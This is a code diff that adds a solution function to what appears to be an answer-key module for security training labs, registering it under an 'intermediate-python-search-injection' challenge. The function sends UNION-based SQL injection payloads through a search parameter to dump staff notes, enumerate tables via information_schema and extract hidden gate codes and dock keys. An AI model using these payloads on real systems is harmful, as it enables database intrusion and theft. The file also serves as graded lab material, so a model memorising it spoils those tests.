@@ -93,6 +93,25 @@ def python_debug_pages(lab: Lab) -> dict[str, str]:
     }
 
 
+def python_search_injection(lab: Lab) -> dict[str, str]:
+    def search(term: str) -> str:
+        return lab.request("/search?" + urlencode({"route": term}))[2]
+
+    notes = search("zz%' UNION SELECT 9, author, note, 0 FROM staff_notes -- ")
+    tables = search(
+        "zz%' UNION SELECT 9, table_name, table_schema, 0 FROM information_schema.tables"
+        " WHERE table_schema = 'ferry' -- "
+    )
+    names = re.findall(r"9 \| (\w+) \| ferry", tables)
+    # Two tables are unlisted: dock_keys and gate_codes, in alphabetical order.
+    [dock_table, gate_table] = sorted(name for name in names if name not in ("departures", "staff_notes"))
+    return {
+        "staff-note": notes,
+        "gate-codes": search(f"zz%' UNION SELECT 9, code, id, 0 FROM {gate_table} -- "),
+        "dock-key": search(f"zz%' UNION SELECT 9, key_value, key_name, 0 FROM {dock_table} -- "),
+    }
+
+
 def python_input(lab: Lab) -> dict[str, str]:
     def ask(path: str, value: str) -> str:
         return html.unescape(lab.request(f"{path}={quote(value)}")[2])
@@ -2138,6 +2157,7 @@ SOLUTIONS: dict[str, Solution] = {
     "beginner-http-basics-001": http_basics,
     "beginner-sql-injection-001": sql_injection,
     "beginner-python-debug-pages-001": python_debug_pages,
+    "intermediate-python-search-injection-001": python_search_injection,
     "beginner-linux-permissions-001": linux_permissions,
     "beginner-nginx-private-files-001": nginx_private_files,
     "beginner-apache-tidy-server-001": apache_tidy_server,
